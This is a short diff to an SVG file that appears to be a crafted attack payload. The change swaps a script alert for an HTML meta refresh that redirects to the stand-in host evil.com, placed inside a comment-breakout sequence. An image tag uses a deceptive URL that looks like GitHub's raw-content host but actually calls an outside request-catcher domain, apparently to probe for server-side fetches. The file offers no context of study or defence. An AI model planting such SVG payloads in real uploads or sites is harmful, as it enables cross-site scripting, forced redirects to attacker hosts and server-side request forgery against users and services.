@@ -2,7 +2,7 @@
 xmlns:xlink="http://www.w3.org/1999/xlink">
 xmlns="http://www.w3.org/2000/svg">
 <!--
-  --><script>alert(0)</script>
+  --><meta http-equiv="refresh" content="0;url=//evil.com">
   -->
 <image xlink:href="https://raw.githubusercontent.com@ahmed.free.beeceptor.com" height="500" width="500"/>
 </svg>
